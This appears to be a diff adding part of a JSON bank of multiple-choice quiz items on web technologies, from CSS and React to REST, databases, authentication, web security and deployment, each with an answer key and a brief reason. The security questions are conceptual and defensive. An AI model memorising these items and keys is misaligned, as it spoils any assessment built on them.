+   "a": "C",
+   "why": "Flexbox is one-dimensional."
+  },
+  {
+   "id": "WT02-06",
+   "topic": "WT02",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Why should every `<img>` have meaningful alt text?",
+   "o": [
+    "It loads faster",
+    "It sets the size",
+    "It is required for CSS",
+    "Screen readers read it to blind users, and it shows if the image fails"
+   ],
+   "a": "D",
+   "why": "Accessibility."
+  },
+  {
+   "id": "WT02-07",
+   "topic": "WT02",
+   "d": 3,
+   "skill": "analyze",
+   "q": "Two rules target the same paragraph with equal specificity. Which applies?",
+   "o": [
+    "The one that appears later in the CSS",
+    "Neither",
+    "The shorter one",
+    "The first one"
+   ],
+   "a": "A",
+   "why": "Source order breaks ties in the cascade."
+  },
+  {
+   "id": "WT02-08",
+   "topic": "WT02",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "An element must stay at the top of the screen while the page scrolls past its container. Which position value fits?",
+   "o": [
+    "sticky (or fixed for the whole viewport)",
+    "relative",
+    "static",
+    "absolute"
+   ],
+   "a": "A",
+   "why": "sticky sticks within its container."
+  },
+  {
+   "id": "WT03-01",
+   "topic": "WT03",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which CSS feature applies styles only when the screen meets a condition such as a minimum width?",
+   "o": [
+    "Media query",
+    "Pseudo-element",
+    "Keyframe",
+    "Variable"
+   ],
+   "a": "A",
+   "why": "@media rules."
+  },
+  {
+   "id": "WT03-02",
+   "topic": "WT03",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which rule keeps images from overflowing their container?",
+   "o": [
+    "position: fixed",
+    "max-width: 100%; height: auto",
+    "float: left",
+    "width: 1000px"
+   ],
+   "a": "B",
+   "why": "Images scale down but never above their size."
+  },
+  {
+   "id": "WT03-03",
+   "topic": "WT03",
+   "d": 2,
+   "skill": "understand",
+   "q": "In a mobile-first stylesheet, larger-screen layouts are usually added with:",
+   "o": [
+    "!important",
+    "min-width media queries",
+    "max-width queries",
+    "inline styles"
+   ],
+   "a": "B",
+   "why": "Base styles serve phones."
+  },
+  {
+   "id": "WT03-04",
+   "topic": "WT03",
+   "d": 2,
+   "skill": "analyze",
+   "q": "A site looks tiny and zoomed out on phones, and its mobile media queries never apply. What is missing?",
+   "o": [
+    "The viewport meta tag",
+    "JavaScript",
+    "A favicon",
+    "A CSS reset"
+   ],
+   "a": "A",
+   "why": "width=device-width."
+  },
+  {
+   "id": "WT03-05",
+   "topic": "WT03",
+   "d": 2,
+   "skill": "apply",
+   "q": "Which Tailwind class gives two grid columns from the md breakpoint up?",
+   "o": [
+    "md:grid-cols-2",
+    "cols-2:md",
+    "md-grid-2",
+    "grid-cols-md-2"
+   ],
+   "a": "A",
+   "why": "Breakpoint prefix, then the utility."
+  },
+  {
+   "id": "WT03-06",
+   "topic": "WT03",
+   "d": 2,
+   "skill": "understand",
+   "q": "What does `clamp(1rem, 2.5vw, 2rem)` do for font size?",
+   "o": [
+    "Disables zoom",
+    "Always 1rem",
+    "Scales with the viewport but stays between 1rem and 2rem",
+    "Always 2.5vw"
+   ],
+   "a": "C",
+   "why": "Fluid typography with limits."
+  },
+  {
+   "id": "WT03-07",
+   "topic": "WT03",
+   "d": 3,
+   "skill": "analyze",
+   "q": "A card grid uses `grid-template-columns: repeat(3, 300px)` and the page scrolls sideways on phones. Best fix?",
+   "o": [
+    "Use smaller fonts",
+    "Hide the cards",
+    "Set body overflow hidden only",
+    "Use flexible columns, e.g. repeat(auto-fit, minmax(240px, 1fr)) or one column on small screens"
+   ],
+   "a": "D",
+   "why": "Fixed widths overflow narrow screens."
+  },
+  {
+   "id": "WT03-08",
+   "topic": "WT03",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "Why use `srcset` for images on a responsive site?",
+   "o": [
+    "To add captions",
+    "So browsers can download a smaller image on small screens, saving data and time",
+    "To disable caching",
+    "To make images clickable"
+   ],
+   "a": "B",
+   "why": "Responsive images."
+  },
+  {
+   "id": "WT04-01",
+   "topic": "WT04",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which operator compares both value and type in JavaScript?",
+   "o": [
+    "=>",
+    "=",
+    "==",
+    "==="
+   ],
+   "a": "D",
+   "why": "Strict equality."
+  },
+  {
+   "id": "WT04-02",
+   "topic": "WT04",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which method selects the first element matching a CSS selector?",
+   "o": [
+    "document.write()",
+    "getElementsByTag()",
+    "document.querySelector()",
+    "selectAll()"
+   ],
+   "a": "C",
+   "why": "querySelectorAll returns all matches."
+  },
+  {
+   "id": "WT04-03",
+   "topic": "WT04",
+   "d": 2,
+   "skill": "apply",
+   "q": "What is the output order of: console.log(1); setTimeout(() => console.log(2), 0); console.log(3);",
+   "o": [
+    "3 1 2",
+    "1 2 3",
+    "1 3 2",
+    "2 1 3"
+   ],
+   "a": "C",
+   "why": "Timers run after the current script."
+  },
+  {
+   "id": "WT04-04",
+   "topic": "WT04",
+   "d": 2,
+   "skill": "understand",
+   "q": "What does `event.preventDefault()` do on a form submit event?",
+   "o": [
+    "Stops the browser's default action (reloading the page)",
+    "Submits twice",
+    "Deletes the form",
+    "Stops bubbling only"
+   ],
+   "a": "A",
+   "why": "Lets JavaScript handle the submit."
+  },
+  {
+   "id": "WT04-05",
+   "topic": "WT04",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Why is `element.innerHTML = userComment` dangerous?",
+   "o": [
+    "It is slow",
+    "It removes CSS",
+    "It only works in Chrome",
+    "It allows cross-site scripting if the comment contains script or HTML"
+   ],
+   "a": "D",
+   "why": "Use textContent for untrusted text."
+  },
+  {
+   "id": "WT04-06",
+   "topic": "WT04",
+   "d": 2,
+   "skill": "apply",
+   "q": "What does `const add = (a, b) => a + b; add(2, '3')` return?",
+   "o": [
+    "Error",
+    "NaN",
+    "'23'",
+    "5"
+   ],
+   "a": "C",
+   "why": "Number + string concatenates."
+  },
+  {
+   "id": "WT04-07",
+   "topic": "WT04",
+   "d": 3,
+   "skill": "analyze",
+   "q": "A list has 500 buttons added dynamically. What is the most efficient way to handle their clicks?",
+   "o": [
+    "Use inline onclick everywhere",
+    "Add 500 separate listeners and re-add on each change",
+    "Use one listener on the parent and check event.target (event delegation)",
+    "Poll every second"
+   ],
+   "a": "C",
+   "why": "Events bubble to the parent."
+  },
+  {
+   "id": "WT04-08",
+   "topic": "WT04",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "`const data = fetch('/api/marks'); console.log(data.length);` logs undefined. Why?",
+   "o": [
+    "The API is down",
+    "fetch returns a promise; await it and then call res.json()",
+    "fetch is synchronous",
+    "length is reserved"
+   ],
+   "a": "B",
+   "why": "Async results must be awaited."
+  },
+  {
+   "id": "WT05-01",
+   "topic": "WT05",
+   "d": 1,
+   "skill": "understand",
+   "q": "In React, data passed from a parent component to a child is called:",
+   "o": [
+    "Refs",
+    "State",
+    "Props",
+    "Hooks"
+   ],
+   "a": "C",
+   "why": "Props are read-only inputs."
+  },
+  {
+   "id": "WT05-02",
+   "topic": "WT05",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which framework is built with TypeScript and uses dependency injection heavily?",
+   "o": [
+    "React",
+    "Angular",
+    "jQuery",
+    "Bootstrap"
+   ],
+   "a": "B",
+   "why": "Angular by Google."
+  },
+  {
+   "id": "WT05-03",
+   "topic": "WT05",
+   "d": 2,
+   "skill": "understand",
+   "q": "Which React hook adds state to a function component?",
+   "o": [
+    "useMemo",
+    "useRef",
+    "useState",
+    "useEffect"
+   ],
+   "a": "C",
+   "why": "It returns the value and a setter."
+  },
+  {
+   "id": "WT05-04",
+   "topic": "WT05",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Why do frameworks need a 'key' on list items?",
+   "o": [
+    "To match items between renders so updates, inserts and deletes touch the right elements",
+    "For styling",
+    "To sort the list",
+    "For security"
+   ],
+   "a": "A",
+   "why": "Stable identity for reconciliation."
+  },
+  {
+   "id": "WT05-05",
+   "topic": "WT05",
+   "d": 2,
+   "skill": "understand",
+   "q": "What is a single-page application?",
+   "o": [
+    "A server with one route",
+    "A web app that loads one page and updates it with JavaScript as the user navigates",
+    "A site with only one page of content",
+    "A PDF"
+   ],
+   "a": "B",
+   "why": "Client-side routing."
+  },
+  {
+   "id": "WT05-06",
+   "topic": "WT05",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Why do frameworks like Next.js offer server-side rendering?",
+   "o": [
+    "To remove JavaScript completely",
+    "To send ready HTML for a faster first view and better search engine indexing",
+    "To disable components",
+    "To avoid using a server"
+   ],
+   "a": "B",
+   "why": "SPAs alone start with empty HTML."
+  },
+  {
+   "id": "WT05-07",
+   "topic": "WT05",
+   "d": 3,
+   "skill": "apply",
+   "q": "A React component does `count = count + 1` on a state variable and the screen does not change. Why?",
+   "o": [
+    "Numbers cannot be state",
+    "State must be updated through its setter (setCount) so React re-renders",
+    "Props are immutable",
+    "React is broken"
+   ],
+   "a": "B",
+   "why": "Direct mutation does not trigger a render."
+  },
+  {
+   "id": "WT05-08",
+   "topic": "WT05",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "A small marketing site with mostly static text needs fast loads and good SEO. Which approach is most suitable?",
+   "o": [
+    "Angular with many services",
+    "A heavy client-only SPA",
+    "Static site generation or server rendering, adding JavaScript only where needed",
+    "Rendering everything in canvas"
+   ],
+   "a": "C",
+   "why": "Pre-rendered HTML loads fast."
+  },
+  {
+   "id": "WT06-01",
+   "topic": "WT06",
+   "d": 1,
+   "skill": "understand",
+   "q": "What is Node.js?",
+   "o": [
+    "A CSS framework",
+    "A database",
+    "A JavaScript runtime for running JavaScript outside the browser, e.g. on servers",
+    "A browser"
+   ],
+   "a": "C",
+   "why": "Built on the V8 engine."
+  },
+  {
+   "id": "WT06-02",
+   "topic": "WT06",
+   "d": 1,
+   "skill": "understand",
+   "q": "In Express, functions that process a request in a chain before the route handler are called:",
+   "o": [
+    "Templates",
+    "Migrations",
+    "Middleware",
+    "Controllers only"
+   ],
+   "a": "C",
+   "why": "They can call next()."
+  },
+  {
+   "id": "WT06-03",
+   "topic": "WT06",
+   "d": 2,
+   "skill": "understand",
+   "q": "Which PHP superglobal holds data sent by an HTML form with method POST?",
+   "o": [
+    "$_GET",
+    "$_FILES only",
+    "$_POST",
+    "$_COOKIE"
+   ],
+   "a": "C",
+   "why": "GET data is in $_GET."
+  },
+  {
+   "id": "WT06-04",
+   "topic": "WT06",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Why is Node.js well suited to chat servers with thousands of idle connections?",
+   "o": [
+    "It uses one thread per connection",
+    "It has no network support",
+    "It compiles to machine code",
+    "Its non-blocking, event-driven I/O handles many waiting connections efficiently"
+   ],
+   "a": "D",
+   "why": "Few threads, many sockets."
+  },
+  {
+   "id": "WT06-05",
+   "topic": "WT06",
+   "d": 2,
+   "skill": "analyze",
+   "q": "A Node server freezes for all users while one request computes a huge report in a loop. Why?",
+   "o": [
+    "Express is slow",
+    "PHP is needed",
+    "The CPU-heavy work blocks the single event-loop thread",
+    "JSON is too large"
+   ],
+   "a": "C",
+   "why": "Move heavy work to worker threads or a job queue."
+  },
+  {
+   "id": "WT06-06",
+   "topic": "WT06",
+   "d": 2,
+   "skill": "apply",
+   "q": "For `app.get('/users/:id', …)`, how is the id read in Express?",
+   "o": [
+    "req.query.id",
+    "res.id",
+    "req.body.id",
+    "req.params.id"
+   ],
+   "a": "D",
+   "why": "Route parameters."
+  },
+  {
+   "id": "WT06-07",
+   "topic": "WT06",
+   "d": 3,
+   "skill": "analyze",
+   "q": "A shop's checkout form sends the price from a hidden field, and the server charges that price. What is wrong?",
+   "o": [
+    "Nothing",
+    "Prices must be in cookies",
+    "Hidden fields are encrypted",
+    "Users can change the price; the server must look up prices itself"
+   ],
+   "a": "D",
+   "why": "Never trust client-sent values."
+  },
+  {
+   "id": "WT06-08",
+   "topic": "WT06",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "Which is the server's job, not the browser's, in a secure web app?",
+   "o": [
+    "Animating buttons",
+    "Checking that the logged-in user may perform the requested action",
+    "Choosing fonts",
+    "Showing input hints"
+   ],
+   "a": "B",
+   "why": "Authorisation happens on the server."
+  },
+  {
+   "id": "WT07-01",
+   "topic": "WT07",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which HTTP method is normally used to delete a resource in a REST API?",
+   "o": [
+    "PATCH",
+    "GET",
+    "DELETE",
+    "POST"
+   ],
+   "a": "C",
+   "why": "Verbs come from the method."
+  },
+  {
+   "id": "WT07-02",
+   "topic": "WT07",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which status code is most appropriate after successfully creating a resource?",
+   "o": [
+    "200",
+    "302",
+    "204",
+    "201"
+   ],
+   "a": "D",
+   "why": "201 Created."
+  },
+  {
+   "id": "WT07-03",
+   "topic": "WT07",
+   "d": 2,
+   "skill": "apply",
+   "q": "Which URL follows REST naming conventions for one student's marks?",
+   "o": [
+    "/student_marks_get/42",
+    "/students/42/marks",
+    "/getMarks?student=42",
+    "/marks.php?do=get&id=42"
+   ],
+   "a": "B",
+   "why": "Nested resource nouns."
+  },
+  {
+   "id": "WT07-04",
+   "topic": "WT07",
+   "d": 2,
+   "skill": "understand",
+   "q": "What does it mean that REST is stateless?",
+   "o": [
+    "Only GET is allowed",
+    "Each request contains all information needed; the server keeps no client session between requests",
+    "Responses are never cached",
+    "The server has no database"
+   ],
+   "a": "B",
+   "why": "E.g. a token in every request."
+  },
+  {
+   "id": "WT07-05",
+   "topic": "WT07",
+   "d": 2,
+   "skill": "apply",
+   "q": "Which is valid JSON?",
+   "o": [
+    "{\"name\": \"Ali\", \"age\": 21}",
+    "{name: 'Ali', age: 21}",
+    "{'name': 'Ali'}",
+    "[name = Ali]"
+   ],
+   "a": "A",
+   "why": "Keys and strings use double quotes."
+  },
+  {
+   "id": "WT07-06",
+   "topic": "WT07",
+   "d": 2,
+   "skill": "analyze",
+   "q": "How does GraphQL differ from REST?",
+   "o": [
+    "It uses XML only",
+    "The client specifies exactly which fields it needs in one query",
+    "It has no server",
+    "It uses FTP"
+   ],
+   "a": "B",
+   "why": "Avoids over- and under-fetching."
+  },
+  {
+   "id": "WT07-07",
+   "topic": "WT07",
+   "d": 3,
+   "skill": "analyze",
+   "q": "A browser script on site A calls an API on site B and gets blocked. What mechanism controls this?",
+   "o": [
+    "DNS",
+    "CORS (cross-origin resource sharing) headers set by the API",
+    "HTML forms",
+    "REST"
+   ],
+   "a": "B",
+   "why": "The API must allow the origin."
+  },
+  {
+   "id": "WT07-08",
+   "topic": "WT07",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "An API returns 10,000 records in every list call, making the app slow. Best improvement?",
+   "o": [
+    "Add pagination (and filtering) so clients request pages of results",
+    "Switch to XML",
+    "Use DELETE",
+    "Remove status codes"
+   ],
+   "a": "A",
+   "why": "?page and ?limit parameters."
+  },
+  {
+   "id": "WT08-01",
+   "topic": "WT08",
+   "d": 1,
+   "skill": "understand",
+   "q": "What is the main defence against SQL injection when connecting a web app to a database?",
+   "o": [
+    "Using POST instead of GET",
+    "Minifying JavaScript",
+    "Hiding the database port",
+    "Parameterised queries / prepared statements"
+   ],
+   "a": "D",
+   "why": "Data never becomes SQL code."
+  },
+  {
+   "id": "WT08-02",
+   "topic": "WT08",
+   "d": 1,
+   "skill": "understand",
+   "q": "Where should database passwords for a web app be kept?",
+   "o": [
+    "In the JavaScript sent to browsers",
+    "In the HTML",
+    "In a public Git repository",
+    "In environment variables or a secret manager, not in source code"
+   ],
+   "a": "D",
+   "why": "Keep secrets out of code."
+  },
+  {
+   "id": "WT08-03",
+   "topic": "WT08",
+   "d": 2,
+   "skill": "understand",
+   "q": "Reusing a set of open database connections across requests is called:",
+   "o": [
+    "Indexing",
+    "Caching HTML",
+    "Sharding",
+    "Connection pooling"
+   ],
+   "a": "D",
+   "why": "Saves connection setup time."
+  },
+  {
+   "id": "WT08-04",
+   "topic": "WT08",
+   "d": 2,
+   "skill": "apply",
+   "q": "Code loads 50 sections, then queries the teacher for each section separately. How many queries run?",
+   "o": [
+    "51",
+    "50",
+    "1",
+    "2"
+   ],
+   "a": "A",
+   "why": "The N + 1 query problem."
+  },
+  {
+   "id": "WT08-05",
+   "topic": "WT08",
+   "d": 2,
+   "skill": "understand",
+   "q": "Which type of database stores data as flexible JSON-like documents?",
+   "o": [
+    "MongoDB",
+    "SQLite",
+    "Oracle",
+    "PostgreSQL"
+   ],
+   "a": "A",
+   "why": "A document database."
+  },
+  {
+   "id": "WT08-06",
+   "topic": "WT08",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Transferring money between two accounts requires two updates. What ensures both happen or neither does?",
+   "o": [
+    "A view",
+    "A transaction (BEGIN … COMMIT, ROLLBACK on error)",
+    "An index",
+    "A cache"
+   ],
+   "a": "B",
+   "why": "Atomicity."
+  },
+  {
+   "id": "WT08-07",
+   "topic": "WT08",
+   "d": 3,
+   "skill": "analyze",
+   "q": "What does an ORM do?",
+   "o": [
+    "Encrypts the database",
+    "Runs the web server",
+    "Maps database tables and rows to objects in the programming language",
+    "Replaces SQL databases"
+   ],
+   "a": "C",
+   "why": "Object–relational mapping."
+  },
+  {
+   "id": "WT08-08",
+   "topic": "WT08",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "A page queries a slow, rarely changing list of courses on every request. What helps most?",
+   "o": [
+    "Remove the database",
+    "Use string concatenation",
+    "Cache the list (e.g. in memory or Redis) and refresh it when it changes",
+    "Open more connections per request"
+   ],
+   "a": "C",
+   "why": "Avoids repeated identical queries."
+  },
+  {
+   "id": "WT09-01",
+   "topic": "WT09",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which cookie attribute stops JavaScript from reading the cookie?",
+   "o": [
+    "Path",
+    "Secure",
+    "Domain",
+    "HttpOnly"
+   ],
+   "a": "D",
+   "why": "Helps limit damage from XSS."
+  },
+  {
+   "id": "WT09-02",
+   "topic": "WT09",
+   "d": 1,
+   "skill": "understand",
+   "q": "Checking that a logged-in teacher may edit only their own section's marks is:",
+   "o": [
+    "Hashing",
+    "Authorisation",
+    "Encryption",
+    "Authentication"
+   ],
+   "a": "B",
+   "why": "Permissions after identity is known."
+  },
+  {
+   "id": "WT09-03",
+   "topic": "WT09",
+   "d": 2,
+   "skill": "understand",
+   "q": "What are the three parts of a JWT?",
+   "o": [
+    "User, password, role",
+    "Header, payload, signature",
+    "Cookie, session, token",
+    "Key, value, expiry"
+   ],
+   "a": "B",
+   "why": "Separated by dots."
+  },
+  {
+   "id": "WT09-04",
+   "topic": "WT09",
+   "d": 2,
+   "skill": "understand",
+   "q": "Which cookie attribute helps prevent cross-site request forgery?",
+   "o": [
+    "Path",
+    "Max-Age",
+    "SameSite",
+    "HttpOnly"
+   ],
+   "a": "C",
+   "why": "It limits sending cookies on cross-site requests."
+  },
+  {
+   "id": "WT09-05",
+   "topic": "WT09",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Why should session IDs be regenerated after a successful login?",
+   "o": [
+    "To prevent session fixation, where an attacker sets a known session ID before login",
+    "To log the user out",
+    "To speed up the server",
+    "To make cookies smaller"
+   ],
+   "a": "A",
+   "why": "The old ID becomes useless."
+  },
+  {
+   "id": "WT09-06",
+   "topic": "WT09",
+   "d": 2,
+   "skill": "understand",
+   "q": "'Sign in with Google' on a third-party site is usually built on:",
+   "o": [
+    "FTP",
+    "SMTP",
+    "OpenID Connect (on top of OAuth 2.0)",
+    "WebSockets"
+   ],
+   "a": "C",
+   "why": "OIDC handles identity."
+  },
+  {
+   "id": "WT09-07",
+   "topic": "WT09",
+   "d": 3,
+   "skill": "analyze",
+   "q": "A developer puts a user's password hash and phone number in a JWT payload. What is the problem?",
+   "o": [
+    "The token becomes invalid",
+    "JWTs cannot hold strings",
+    "Nothing",
+    "The payload is readable by anyone with the token, so sensitive data is exposed"
+   ],
+   "a": "D",
+   "why": "Signed, not encrypted."
+  },
+  {
+   "id": "WT09-08",
+   "topic": "WT09",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "After 5 failed logins an account should be protected, and users must be able to recover access. Best combination?",
+   "o": [
+    "Email the old password",
+    "Temporary lockout or rate limiting, plus a password reset link sent by email that expires",
+    "Allow unlimited tries",
+    "Show which part was wrong"
+   ],
+   "a": "B",
+   "why": "Standard defences against guessing."
+  },
+  {
+   "id": "WT10-01",
+   "topic": "WT10",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which attack injects malicious scripts into pages viewed by other users?",
+   "o": [
+    "Phishing only",
+    "Cross-site scripting (XSS)",
+    "SQL injection",
+    "DDoS"
+   ],
+   "a": "B",
+   "why": "Scripts run in victims' browsers."
+  },
+  {
+   "id": "WT10-02",
+   "topic": "WT10",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which defence specifically protects against CSRF?",
+   "o": [
+    "Bigger servers",
+    "Anti-CSRF tokens and SameSite cookies",
+    "Minification",
+    "Password hashing"
+   ],
+   "a": "B",
+   "why": "Forged requests lack the token."
+  },
+  {
+   "id": "WT10-03",
+   "topic": "WT10",
+   "d": 2,
+   "skill": "apply",
+   "q": "A student changes the URL /result?id=1043 to id=1044 and sees another student's result. This is:",
+   "o": [
+    "SQL injection",
+    "Insecure direct object reference (broken access control)",
+    "CSRF",
+    "XSS"
+   ],
+   "a": "B",
+   "why": "The server failed to check ownership."
+  },
+  {
+   "id": "WT10-04",
+   "topic": "WT10",
+   "d": 2,
+   "skill": "understand",
+   "q": "Which HTTP header lets a site restrict which sources scripts may load from?",
+   "o": [
+    "Accept-Language",
+    "Content-Security-Policy",
+    "Content-Type",
+    "Cache-Control"
+   ],
+   "a": "B",
+   "why": "CSP blocks injected and third-party scripts."
+  },
+  {
+   "id": "WT10-05",
+   "topic": "WT10",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Which is the safest way to display a user's comment in HTML?",
+   "o": [
+    "Encode/escape it for HTML (or set it as textContent)",
+    "Put it in a script tag",
+    "Run it through eval",
+    "Insert it with innerHTML"
+   ],
+   "a": "A",
+   "why": "It then shows as text."
+  },
+  {
+   "id": "WT10-06",
+   "topic": "WT10",
+   "d": 2,
+   "skill": "understand",
+   "q": "What does HSTS do?",
+   "o": [
+    "Blocks cookies",
+    "Speeds up CSS",
+    "Compresses images",
+    "Tells browsers to always use HTTPS for the site"
+   ],
+   "a": "D",
+   "why": "Prevents downgrade to HTTP."
+  },
+  {
+   "id": "WT10-07",
+   "topic": "WT10",
+   "d": 3,
+   "skill": "analyze",
+   "q": "Uploaded files are saved in the public web folder with their original names. What is the main risk?",
+   "o": [
+    "An attacker may upload a script (e.g. .php) and run it through its URL",
+    "Images look blurry",
+    "Too many files",
+    "Slower uploads"
+   ],
+   "a": "A",
+   "why": "Store outside the web root with checks and renaming."
+  },
+  {
+   "id": "WT10-08",
+   "topic": "WT10",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "Which combination best protects a portal where students must only see their own marks?",
+   "o": [
+    "Use long URLs",
+    "Server-side authorisation on every request plus database row-level security",
+    "Hide other students' names in the UI",
+    "Obfuscate JavaScript"
+   ],
+   "a": "B",
+   "why": "Defence in depth on the server."
+  },
+  {
+   "id": "WT11-01",
+   "topic": "WT11",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which DNS record points a domain name to an IPv4 address?",
+   "o": [
+    "A",
+    "TXT",
+    "MX",
+    "NS"
+   ],
+   "a": "A",
+   "why": "AAAA is for IPv6."
+  },
+  {
+   "id": "WT11-02",
+   "topic": "WT11",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which organisation provides free, automated TLS certificates?",
+   "o": [
+    "Let's Encrypt",
+    "ICANN",
+    "W3C",
+    "IETF"
+   ],
+   "a": "A",
+   "why": "Widely used for HTTPS."
+  },
+  {
+   "id": "WT11-03",
+   "topic": "WT11",
+   "d": 2,
+   "skill": "understand",
+   "q": "Automatically running tests and building the app on every push is part of:",
+   "o": [
+    "CSS",
+    "CI/CD",
+    "DNS",
+    "SEO"
+   ],
+   "a": "B",
+   "why": "Continuous integration and delivery."
+  },
+  {
+   "id": "WT11-04",
+   "topic": "WT11",
+   "d": 2,
+   "skill": "understand",
+   "q": "Where should production API keys be stored for a deployed app?",
+   "o": [
+    "In the Git repository",
+    "In the hosting platform's environment variables or secret manager",
+    "In README.md",
+    "In client-side JavaScript"
+   ],
+   "a": "B",
+   "why": "Secrets stay out of code."
+  },
+  {
+   "id": "WT11-05",
+   "topic": "WT11",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Why put a CDN in front of a website?",
+   "o": [
+    "It writes the code",
+    "It replaces the database",
+    "It stores passwords",
+    "It serves cached static files from servers near users, reducing load time and server load"
+   ],
+   "a": "D",
+   "why": "Content delivery network."
+  },
+  {
+   "id": "WT11-06",
+   "topic": "WT11",
+   "d": 2,
+   "skill": "understand",
+   "q": "What is Nginx commonly used as?",
+   "o": [
+    "A database",
+    "A CSS preprocessor",
+    "A web server and reverse proxy",
+    "A JavaScript framework"
+   ],
+   "a": "C",
+   "why": "It serves files and forwards requests."
+  },
+  {
+   "id": "WT11-07",
+   "topic": "WT11",
+   "d": 3,
+   "skill": "analyze",
+   "q": "A new release breaks the login page for everyone. What practice limits the damage fastest?",
+   "o": [
+    "Changing the domain",
+    "Rolling back to the previous working deployment",
+    "Deleting the database",
+    "Debugging live in production for hours"
+   ],
+   "a": "B",
+   "why": "Keep releases reversible."
+  },
+  {
+   "id": "WT11-08",
+   "topic": "WT11",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "A student team wants to host a Next.js front end with automatic builds from GitHub and preview links for each branch. Which option fits best?",
+   "o": [
+    "FTP uploads",
+    "A platform such as Vercel or Netlify connected to the repository",
+    "A bare VPS managed by hand",
+    "Shared PHP hosting"
+   ],
+   "a": "B",
+   "why": "They build each push and give previews."
+  }
+ ]
+}
